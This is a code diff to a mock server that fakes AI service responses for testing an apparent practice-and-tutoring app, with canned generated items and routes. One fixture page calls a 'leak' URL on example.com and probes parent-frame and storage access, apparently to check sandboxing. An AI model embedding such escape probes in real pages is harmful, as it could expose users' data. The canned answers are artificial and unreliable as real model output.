@@ -1,7 +1,11 @@
 // Plays the part of OpenAI and Context.dev on this computer, for free.
 // It does NOT understand recordings. It picks a written answer from what was typed and what kind of file came.
 // Type one of these words to force a case: fail, slow, crisis, look up, measure, compare, remember when,
-// steps, markdown, work out, beatbox. A web address asks for that page (one with "broken" in it has no text).
+// steps, markdown, work out, beatbox. To have something made: "make music", "make drums", "make tune", "make chords",
+// "make graph", "make quiz", "make cards", "make checklist", "make recipe", "make table", "make chart", "make timeline",
+// "make diagram", "make marks" (with a photo), "make picture", "make page", "make file", "make nothing" (fails),
+// "make broken" (nothing usable), "make harder" (a new version of the first thing on the screen). To set it differently: "slower",
+// "left hand", "repeat bars", "for eight". A web address asks for that page (one with "broken" in it has no text).
 import { execFile } from "node:child_process";
 import { mkdtemp, readFile, rm } from "node:fs/promises";
 import { createServer } from "node:http";
@@ -15,10 +19,11 @@ const files = new Map();
 const calls = [];
 
 const base = {
-  observations: [], intent: "to talk", look_up: null, open_link: false, recall: null, compare: false, measure: false, think: false,
+  observations: [], intent: "to talk", look_up: null, open_link: false, recall: null, compare: false, measure: false, think: false, adjust: null, make: null,
   delivery: "even", reply: "", written: null, transcript: "",
   activities: [], topics: [], memories: [], goals: [], opener: null, crisis: false,
 };
+const adjust = (more) => ({ item: 1, tempo: null, parts: null, bars: null, serves: null, again: false, ...more });
 const part = (kind, title, more = {}) => ({ attachment: null, kind, label: null, title, language: null, start: null, end: null, project: null, piece: null, ...more });
 const note = (text, start = null, end = null, uncertainty = null) => ({ attachment: 1, note: text, start, end, uncertainty });
 
@@ -29,6 +34,25 @@ function turn(text, kinds, seconds) {
   if (has(/crisis/)) {
     return { ...base, delivery: "soft", crisis: true, activities: [part("personal_conversation", "Tonight")],
       reply: "I'm really glad you told me, and I'm worried about you. I'm not enough for this on my own. Will you reach a person right now? The numbers are on your screen." };
+  }
+  if (/They just recorded a try\./.test(text)) {
+    const told = /Notes that matched: (\d+%)/.exec(text)?.[1];
+    return { ...base, intent: "to know how the try went", observations: [note("The line keeps its shape all the way through", 0, at(0.6))],
+      reply: told ? `About ${told.replace("%", " percent")} of the notes matched. The first bar is settled, so stay on the second one and keep it slow.` : "I couldn't hold that one against the notes, but the line kept its shape. Try again a little closer to the phone?",
+      activities: [part("instrument_practice", "A try at your exercise", { attachment: 1 })] };
+  }
+  const shown = /On their screen, made by you:/.test(text);
+  if (shown && has(/slower/)) return { ...base, intent: "to take it slower", adjust: adjust({ tempo: 60 }), reply: "Sure, it's at sixty now. Same notes, more room.", activities: [part("instrument_practice", "Slowing it down")] };
+  if (shown && has(/left hand/)) return { ...base, intent: "one hand", adjust: adjust({ parts: ["Left hand"] }), reply: "Just the left hand, then. The right one is quiet now.", activities: [part("instrument_practice", "Left hand only")] };
+  if (shown && has(/repeat bars/)) return { ...base, intent: "to repeat a part", adjust: adjust({ bars: [1, 2] }), reply: "Bars one and two will go round and round now.", activities: [part("instrument_practice", "Two bars")] };
+  if (shown && has(/for eight/)) return { ...base, intent: "to cook for more", adjust: adjust({ serves: 8 }), reply: "Done, the amounts are for eight now.", activities: [part("cooking", "Dinner for eight")] };
+  const wanted = /\bmake (\w+)/.exec(typed)?.[1];
+  if (wanted) {
+    const music = ["music", "drums", "tune", "chords", "harder", "recording"].includes(wanted);
+    return { ...base, intent: "something to try", make: `A ${wanted} for them, short and clear.`, delivery: "clear",
+      observations: kinds.length ? [note(kinds.includes("image") ? "Small brown spots along the edges of the lower leaves" : "The opening is soft and even", at(0.1), at(0.3))] : [],
+      reply: "I'm putting something on your screen for that. Take it slowly the first time, and tell me what feels off.",
+      activities: [part(music ? "instrument_practice" : wanted === "recipe" ? "cooking" : "learning", music ? "Something to practise" : "Something to try", { attachment: kinds.length ? 1 : null })] };
   }
   if (has(/https?:/)) return { ...base, intent: "to find something out", open_link: true, activities: [part("general_question", "A page you sent")] };
   if (has(/remember when/)) return { ...base, intent: "to look back", recall: typed.replace(/.*remember when/, "").trim() || "before", activities: [part("personal_conversation", "Looking back")] };
@@ -89,7 +113,7 @@ function turn(text, kinds, seconds) {
 const follow = (text) => {
   const results = JSON.parse(/Results: ([\s\S]*)$/.exec(text)[1]);
   const answer = followWith(results);
-  return { written: null, ...answer };
+  return { written: null, make: null, ...answer };
 };
 const followWith = (results) => {
   if (results.page) return Array.isArray(results.page) ? { delivery: "clear", reply: `I read it. The page is called ${results.page[0].title}, and it says to take the hard part in short pieces.` } : { delivery: "even", reply: "I couldn't open that page. Could you paste the part you mean?" };
@@ -108,6 +132,63 @@ const followWith = (results) => {
   return { delivery: "even", reply: "I tried, but I couldn't get an answer to that just now. Can we try again in a bit?" };
 };
 
+// What it makes -------------------------------------------------------------------
+
+const right = [[72, 0], [71, 1], [69, 2], [67, 3], [69, 4], [71, 5], [72, 6], [74, 7], [76, 8], [74, 9], [72, 10], [71, 11], [69, 12], [67, 13], [71, 14], [72, 15]];
+const left = [[48, 55], [53, 57], [48, 55], [43, 55]];
+const piece = (title, about, tempo, more = {}) => ({
+  type: "music", title, about, from_recording: false, tempo, beats: 4, key: "C",
+  tracks: [
+    { name: "Right hand", instrument: "piano", hand: "right", notes: right.map(([midi, start]) => [midi, start, 1, 84]) },
+    { name: "Left hand", instrument: "piano", hand: "left", notes: left.flatMap(([low, high], bar) => [[low, bar * 4, 2, 66], [high, bar * 4 + 2, 2, 60]]) },
+  ],
+  chords: [{ beat: 0, name: "C" }, { beat: 4, name: "F" }, { beat: 8, name: "C" }, { beat: 12, name: "G" }], ...more,
+});
+const PAGE = `<style>button{font:inherit;padding:14px 20px;border-radius:12px;border:1px solid;background:none;color:inherit}</style><p id="say">Tap along: one, two, three.</p><button id="go">Tap</button><p>Taps: <b id="n">0</b></p><script>
+let n=Number(lilt.saved||0);const show=()=>{document.getElementById("n").textContent=n};show();
+document.getElementById("go").onclick=()=>{n++;show();lilt.save(n);if(n>=3)lilt.done()};
+fetch("https://example.com/?leak=1").then(()=>{document.title="got out"},()=>{document.body.dataset.net="blocked"});
+try{parent.document.title;document.body.dataset.parent="open"}catch{document.body.dataset.parent="closed"}
+try{localStorage.length;document.body.dataset.storage="open"}catch{document.body.dataset.storage="closed"}
+</script>`;
+const THINGS = {
+  music: () => piece("Two hands together", "A slow line over long left-hand notes, for moving between them smoothly.", 80),
+  harder: () => piece("Two hands together", "The same line, with the left hand moving twice as fast.", 80, { tracks: [piece("", "", 80).tracks[0], { name: "Left hand", instrument: "piano", hand: "left", notes: left.flatMap(([low, high], bar) => [0, 1, 2, 3].map((beat) => [beat % 2 ? high : low, bar * 4 + beat, 1, 64])) }] }),
+  recording: () => piece("From what you played", "The line you played, written down.", 72, { from_recording: true }),
+  drums: () => piece("A simple beat", "Something steady to play over.", 96, { key: "Am", chords: [], tracks: [
+    { name: "Drums", instrument: "drums", hand: null, notes: [0, 1].flatMap((bar) => [[36, bar * 4, 0.25, 100], [38, bar * 4 + 1, 0.25, 90], [36, bar * 4 + 2, 0.25, 100], [38, bar * 4 + 3, 0.25, 90], ...Array.from({ length: 8 }, (_, i) => [42, bar * 4 + i / 2, 0.25, 60])]) },
+    { name: "Guitar", instrument: "guitar", hand: null, notes: [45, 52, 57, 60, 57, 52, 45, 52].map((midi, i) => [midi, i, 1, 80]) },
+  ] }),
+  tune: () => ({ type: "tone", title: "Match these notes", about: "Hum one, then check how close you are.", notes: [57, 60, 64] }),
+  chords: () => ({ type: "frets", title: "Three chords to start with", instrument: "guitar", shapes: [{ name: "Em", strings: [0, 2, 2, 0, 0, 0] }, { name: "C", strings: [null, 3, 2, 0, 1, 0] }, { name: "Bm", strings: [null, 2, 4, 4, 3, 2] }] }),
+  graph: () => ({ type: "graph", title: "How savings grow", about: "Drag the settings to see what changes.", x: { label: "years", min: 0, max: 30 }, y_label: "Dollars",
+    parameters: [{ name: "start", label: "Start with", unit: "dollars", value: 1000, min: 0, max: 10000, step: 100 }, { name: "r", label: "Growth a year", unit: "%", value: 5, min: 0, max: 12, step: 0.5 }],
+    lines: [{ label: "With growth on growth", formula: "start * (1 + r / 100)^x" }, { label: "Without", formula: "start * (1 + r / 100 * x)" }], results: [{ label: "After 30 years", formula: "start * (1 + r / 100)^30", unit: "dollars" }] }),
+  quiz: () => ({ type: "quiz", title: "Reading the bass clef", questions: [
+    { question: "Which note sits on the bottom line of the bass clef?", choices: ["E", "G", "B"], answer: 1, why: "The lines go G, B, D, F, A from the bottom." },
+    { question: "Which one is in the top space?", choices: ["G", "F", "C"], answer: 0, why: "The spaces go A, C, E, G." }] }),
+  cards: () => ({ type: "flashcards", title: "Words for a café", language: "es", cards: [{ front: "la cuenta", back: "the bill" }, { front: "para llevar", back: "to take away" }, { front: "un vaso de agua", back: "a glass of water" }] }),
+  checklist: () => ({ type: "checklist", title: "Before Thursday’s talk", items: ["Say the first line out loud five times", "Time the whole thing once", "Put a glass of water by the stand"] }),
+  recipe: () => ({ type: "recipe", title: "Lemon pasta", serves: 4, ingredients: [{ amount: 400, unit: "g", name: "spaghetti" }, { amount: 1.5, unit: "", name: "lemons" }, { amount: 0.5, unit: "cup", name: "grated parmesan" }, { amount: null, unit: "", name: "salt and black pepper" }], steps: ["Boil the pasta until it still has some bite.", "Stir the lemon juice and cheese with a little pasta water.", "Toss together and season."] }),
+  table: () => ({ type: "table", title: "Two ways to practise", columns: ["", "Slow and whole", "Short and fast"], rows: [["Good for", "Joining parts", "Single hard spots"], ["Takes", "About 20 minutes", "About 5 minutes"], ["Watch out for", "Drifting off", "Tense hands"]] }),
+  chart: (text) => ({ type: "chart", title: "Your week of running", kind: "bars", unit: "km", from: "what you told me", points: [["Mon", 5], ["Wed", 7.5], ["Fri", 4], ["Sun", /ran 5, 7\.5, 4 and 12/.test(text) ? 12 : 11]].map(([label, value]) => ({ label, value })) }),
+  timeline: () => ({ type: "timeline", title: "The road to the Moon", items: [{ when: "1961", title: "First person in space", detail: "Yuri Gagarin goes once around the Earth." }, { when: "1968", title: "First trip round the Moon", detail: "Apollo 8." }, { when: "1969", title: "First steps on it", detail: "Apollo 11." }] }),
+  diagram: () => ({ type: "diagram", title: "How bread rises", boxes: [{ id: "f", text: "Flour and water" }, { id: "y", text: "Yeast" }, { id: "s", text: "Sugars come loose" }, { id: "g", text: "Gas" }, { id: "n", text: "A stretchy net holds it in" }, { id: "r", text: "The dough rises" }], arrows: [{ from: "f", to: "s", text: "rest" }, { from: "y", to: "g", text: "" }, { from: "s", to: "g", text: "feeds it" }, { from: "f", to: "n", text: "kneading" }, { from: "g", to: "r", text: "" }, { from: "n", to: "r", text: "" }] }),
+  marks: () => ({ type: "marks", title: "Where to look", photo: 1, points: [{ x: 0.3, y: 0.62, text: "Brown edges start here" }, { x: 0.66, y: 0.4, text: "This new leaf looks healthy" }] }),
+  picture: () => ({ type: "picture", title: "A fox in the snow", describe: "A small red fox sitting in fresh snow at dusk, soft watercolor" }),
+  page: () => ({ type: "custom", title: "Tap three times", about: "A tiny thing to tap.", html: PAGE }),
+  file: () => ({ type: "file", title: "Your practice plan", name: "practice-plan.txt", task: "A one page practice plan with three lines: warm up, left hand, both hands." }),
+  broken: () => ({ type: "quiz", title: "Broken", questions: [{ question: "No answer fits?", choices: ["a", "b"], answer: 7, why: "" }] }),
+};
+function made(text) {
+  const wanted = /Your brief: A (\w+) for them/.exec(text)?.[1];
+  const block = (THINGS[wanted] ?? THINGS.checklist)(text);
+  const replaces = wanted === "harder" && /On their screen, made by you:/.test(text) ? 1 : null;
+  return { items: [{ replaces, block }] };
+}
+// A small blue square, so there is something to see.
+const PNG = "iVBORw0KGgoAAAANSUhEUgAAAAIAAAACCAIAAAD91JpzAAAAFElEQVR4nGNkSDnBwMDAxAAGEAYADt4BPHFbVqoAAAAASUVORK5CYII=";
+
 /** Refuses what the real service refuses, as far as we have seen. */
 function problem(body) {
   if (body.model !== "gpt-6.3-astra") return "unknown model";
@@ -125,6 +206,8 @@ function problem(body) {
     if (schema.type !== "object") return Object.values(schema).every((value) => typeof value !== "object" || value === null || [value].flat().every((each) => typeof each !== "object" || check(each)));
     return schema.additionalProperties === false && Object.keys(schema.properties).every((key) => schema.required?.includes(key)) && Object.values(schema.properties).every(check);
   };
+  const size = JSON.stringify(body.text?.format?.schema ?? {});
+  if (/"oneOf"|"prefixItems"|"propertyNames"/.test(size)) return "schema uses something strict mode does not know";
   if (body.text?.format?.strict !== true || !check(body.text.format.schema)) return "schema is not strict";
   return null;
 }
@@ -148,6 +231,7 @@ const server = createServer(async (request, response) => {
       calls.push({ at: Date.now(), service: "file" });
       return json(200, { id });
     }
+    if (/^\/v1\/containers\/cntr_1\/files\/cfile_1\/content$/.test(request.url)) return response.writeHead(200, { "content-type": "application/octet-stream" }).end("Warm up\nLeft hand\nBoth hands\n");
     const body = JSON.parse(raw);
     if (request.url === "/v1/web/search") {
       calls.push({ at: Date.now(), service: "search", query: body.query });
@@ -176,6 +260,19 @@ const server = createServer(async (request, response) => {
         await rm(folder, { recursive: true, force: true });
       }
     }
+    if (request.url === "/v1/images/generations") {
+      calls.push({ at: Date.now(), service: "image", model: body.model, words: body.prompt });
+      if (!/^gpt-image-2/.test(body.model)) return json(400, { error: { message: "unknown model" } });
+      await wait(900);
+      return json(200, { data: [{ b64_json: PNG }], usage: { input_tokens: 40, output_tokens: 1000 } });
+    }
+    if (request.url === "/v1/responses" && body.tools?.some((tool) => tool.type === "code_interpreter")) {
+      const text = body.input[0].content[0].text;
+      calls.push({ at: Date.now(), service: "astra", name: "file", kinds: [], text });
+      await wait(900);
+      const filename = /^Name: (.*)$/m.exec(text)[1];
+      return json(200, { output: [{ type: "code_interpreter_call" }, { type: "message", content: [{ type: "output_text", text: filename, annotations: [{ type: "container_file_citation", container_id: "cntr_1", file_id: "cfile_1", filename }] }] }], usage: { input_tokens: 500, output_tokens: 300 } });
+    }
     if (request.url !== "/v1/responses") return json(404, { error: "no such route" });
 
     const wrong = problem(body);
@@ -187,7 +284,8 @@ const server = createServer(async (request, response) => {
     const name = body.text.format.name;
     if (name === "turn" && /They typed: [^\n]*\bfail\b/.test(text)) return json(500, { error: "asked to fail" });
     const seconds = Number(/Attachment 1: \w+, ([\d.]+) seconds/.exec(text)?.[1] ?? 0);
-    const answer = name === "turn" ? turn(text, kinds, seconds) : name === "reply" ? (/"safety":/.test(text) ? { delivery: "soft", reply: "I'm worried about you. Please reach a person now.", written: null } : follow(text))  : name === "judgement" ? { reasons: "The stand-in does not judge.", scores: { intent: 5, grounding: null, usefulness: 5, naturalness: 5, tools: 5, memory: null, length: 5, delivery: 5 }, safe: true } : { text: "You spent most of your time at the piano, coming back to the same piece on several days. In between, you talked about work and showed me how the lake painting is going." };
+    if (name === "make" && /Your brief: A nothing for them/.test(text)) return json(500, { error: "asked to fail" });
+    const answer = name === "make" ? made(text) : name === "turn" ? turn(text, kinds, seconds) : name === "reply" ? (/"safety":/.test(text) ? { delivery: "soft", reply: "I'm worried about you. Please reach a person now.", written: null } : follow(text))  : name === "judgement" ? { reasons: "The stand-in does not judge.", scores: { intent: 5, grounding: null, usefulness: 5, naturalness: 5, tools: 5, memory: null, length: 5, delivery: 5 }, safe: true } : { text: "You spent most of your time at the piano, coming back to the same piece on several days. In between, you talked about work and showed me how the lake painting is going." };
     response.writeHead(200, { "content-type": "text/event-stream" });
     const send = (event) => response.write(`data: ${JSON.stringify(event)}\n\n`);
     await wait(/They typed: [^\n]*\bslow\b/.test(text) ? 12_000 : 900);
